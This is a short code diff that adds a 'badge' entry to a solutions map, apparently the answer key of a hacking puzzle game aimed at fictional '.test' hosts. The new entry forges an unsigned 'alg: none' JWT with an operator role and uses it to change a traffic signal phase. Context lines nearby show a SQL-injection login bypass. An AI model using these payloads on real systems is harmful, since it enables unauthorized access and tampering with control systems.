@@ -23,6 +23,10 @@ export const solutions: Record<string, (game: Game) => void> = {
     run(g, `curl -d "user=n.orlova' --&pass=x" http://desk.veresk.test/login`);
     run(g, 'curl -d "signal=J35&phase=NS" http://desk.veresk.test/phase');
   },
+  badge: (g) => {
+    g.vars.T = run(g, `jwt sign '{"alg":"none","typ":"JWT"}' '{"sub":"visitor","role":"operator"}'`);
+    run(g, `curl -H "Authorization: Bearer $T" -d '{"phase":"EW"}' http://pass.veresk.test/signals/J08`);
+  },
 };
 
 export const byId = (id: string) => missions.find((m) => m.id === id)!;
